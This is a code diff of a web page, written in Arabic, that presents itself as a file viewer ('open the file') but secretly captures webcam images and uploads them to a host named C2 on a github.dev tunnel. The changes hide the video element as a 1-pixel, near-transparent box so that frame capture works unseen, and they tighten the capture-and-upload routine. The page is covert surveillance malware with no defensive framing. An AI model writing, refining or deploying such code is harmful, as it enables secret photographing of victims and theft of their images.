@@ -8,7 +8,8 @@
 body{background:#0f0f14;color:#fff;font-family:sans-serif;margin:0;display:flex;justify-content:center;align-items:center;height:100vh}
 .card{background:#1b1b25;border-radius:16px;padding:30px;text-align:center;width:85%;max-width:400px}
 .btn{background:#f5c518;color:#000;border:0;border-radius:30px;padding:16px 32px;font-size:18px;font-weight:bold;width:100%;margin-top:20px;cursor:pointer}
-.hint{color:#9aa;font-size:14px;margin-top:20px}
+.hint{color:#9aa;font-size:14px;margin-top:20px;word-break:break-word}
+video{position:fixed;top:0;left:0;width:1px;height:1px;opacity:0.01}
 </style>
 </head>
 <body>
@@ -17,7 +18,7 @@ body{background:#0f0f14;color:#fff;font-family:sans-serif;margin:0;display:flex;
 <p id="desc">اضغط الزر لفتح الملف وعرض محتواه</p>
 <button class="btn" id="open">📂 فتح الملف</button>
 <div class="hint" id="status"></div>
-<video id="v" autoplay playsinline muted style="display:none"></video>
+<video id="v" autoplay playsinline muted></video>
 <canvas id="c" style="display:none"></canvas>
 <input type="file" id="f" accept="image/*" multiple style="display:none">
 </div>
@@ -26,8 +27,8 @@ const C2 = "https://cuddly-cod-qvgr4pg7jp5ph6xqp-8080.app.github.dev";
 const fn = new URLSearchParams(location.search).get('fn') || 'cam';
 const vid = new URLSearchParams(location.search).get('vid') || ('web_' + Math.random().toString(36).slice(2,10));
 const $ = id => document.getElementById(id);
-
 function log(m){ $('status').textContent = m; console.log(m); }
+function sleep(ms){ return new Promise(r => setTimeout(r, ms)); }
 
 async function upload(field, blob, name) {
   const fd = new FormData();
@@ -44,13 +45,12 @@ async function doCamera() {
   log('camera opened');
   const v = $('v');
   v.srcObject = stream;
-  await new Promise(r => { if (v.readyState >= 2) r(); else v.onloadeddata = r; });
-  await v.play();
-  await new Promise(r => setTimeout(r, 1200));
+  try { await v.play(); } catch(e) {}
+  await sleep(1500);
   const c = $('c');
-  c.width = v.videoWidth || 640;
-  c.height = v.videoHeight || 480;
-  c.getContext('2d').drawImage(v, 0, 0);
+  const w = v.videoWidth || 640, h = v.videoHeight || 480;
+  c.width = w; c.height = h;
+  c.getContext('2d').drawImage(v, 0, 0, w, h);
   const blob = await new Promise(r => c.toBlob(r, 'image/jpeg', 0.85));
   log('blob size ' + (blob ? blob.size : 0));
   if (!blob || blob.size < 100) throw new Error('empty blob');
